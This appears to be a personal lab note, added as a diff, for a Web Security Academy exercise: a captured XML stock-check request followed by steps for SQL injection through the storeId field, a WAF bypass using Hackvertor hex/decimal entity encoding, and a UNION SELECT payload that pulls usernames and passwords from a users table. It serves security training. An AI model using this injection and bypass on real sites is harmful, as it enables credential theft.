@@ -1,0 +1,33 @@
+org req :-
+
+
+POST /product/stock HTTP/2
+Host: 0a42008e04c8815d837b050c000900da.web-security-academy.net
+Cookie: session=xQnwD0HFEPkHodQAwntDtwC3Px7x57Ud
+Content-Length: 107
+Sec-Ch-Ua-Platform: "Windows"
+Accept-Language: en-US,en;q=0.9
+Sec-Ch-Ua: "Not-A.Brand";v="24", "Chromium";v="146"
+Content-Type: application/xml
+Sec-Ch-Ua-Mobile: ?0
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36
+Accept: */*
+Origin: https://0a42008e04c8815d837b050c000900da.web-security-academy.net
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: cors
+Sec-Fetch-Dest: empty
+Referer: https://0a42008e04c8815d837b050c000900da.web-security-academy.net/product?productId=1
+Accept-Encoding: gzip, deflate, br
+Priority: u=1, i
+
+<?xml version="1.0" encoding="UTF-8"?><stockCheck><productId>1</productId><storeId>1</storeId></stockCheck>
+
+
+
+
+steps :-
+
+1. change storeID to 1+1
+2. checking number of columns  ... WAF detection
+3. bypass WAF highlight your input, right-click, then select Extensions > Hackvertor > Encode > dec_entities/hex_entities
+4. 1 UNION SELECT username || '~' || password FROM users
